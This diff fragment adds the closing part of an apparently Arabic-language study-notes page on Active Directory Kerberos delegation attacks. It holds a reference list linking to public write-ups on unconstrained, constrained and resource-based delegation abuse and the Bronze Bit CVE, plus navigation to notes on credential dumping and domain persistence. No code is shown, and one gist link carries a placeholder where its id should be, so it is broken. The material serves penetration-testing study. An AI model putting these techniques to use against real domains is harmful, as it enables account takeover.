+<li><a href="https://synacktiv.com/en/publications/exploring-cross-domain-cross-forest-rbcd-part-2">Synacktiv – Exploring cross-domain &amp; cross-forest RBCD (part 2)</a></li>
+<li><a href="https://mayfly277.github.io/posts/GOADv2-pwning-part10/">mayfly – GOADv2 pwning part 10 (Delegations)</a></li>
+<li><a href="https://www.netspi.com/blog/technical-research/network-pentesting/cve-2020-17049-kerberos-bronze-bit-attack-theory/">NetSPI – CVE-2020-17049 Bronze Bit (theory)</a></li>
+<li><a href="https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation">ired.team – Unconstrained delegation</a> · <a href="https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/resource-based-constrained-delegation-ad-computer-object-take-over-and-privilged-code-execution">RBCD</a></li>
+<li><a href="https://adsecurity.org/?p=1667">adsecurity – Unconstrained delegation</a></li>
+<li><a href="https://gist.github.com/HarmJ0y/%3CNTLM_HASH%3E">harmj0y – RBCD computer takeover (gist)</a></li>
+<li><a href="https://decoder.cloud/2019/03/20/donkeys-guide-to-resource-based-constrained-delegation-from-standard-user-to-da/">decoder – Donkey&#39;s guide to RBCD</a></li>
+<li><a href="https://www.compass-security.com/fileadmin/Research/Presentations/2025_05_Kerberos_Deep_Dive_P5_Constrained_Delegation.pdf">Compass Security – Kerberos Deep Dive‏:‏ Constrained Delegation (PDF)</a> · <a href="https://www.compass-security.com/fileadmin/Research/Presentations/2025_06_Kerberos_Deep_Dive_P6_RBCD.pdf">RBCD (PDF)</a></li>
+<li><a href="https://pentestlab.blog/2022/03/21/unconstrained-delegation/">pentestlab – Unconstrained delegation</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/unconstrained-delegation.html">HackTricks – Unconstrained</a> · <a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/constrained-delegation.html">Constrained</a> · <a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/resource-based-constrained-delegation.html">RBCD</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="النوتة السابقة والتالية"><a rel="prev" href="AD-Credential-Dumping.html"><span>اللي قبلها</span><b dir="ltr">Credential Dumping</b></a><a rel="next" href="AD-Domain-Persistence.html"><span>اللي بعدها</span><b dir="ltr">Domain Persistence</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="ابحث في النوتات"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="مثلًا: RBCD أو DCSync أو باسورد" aria-label="ابحث في النوتات"><button>اقفل</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="الصورة مكبّرة"><form method="dialog"><button>اقفل</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="assets/site.js" defer></script>
+</body>
+</html>
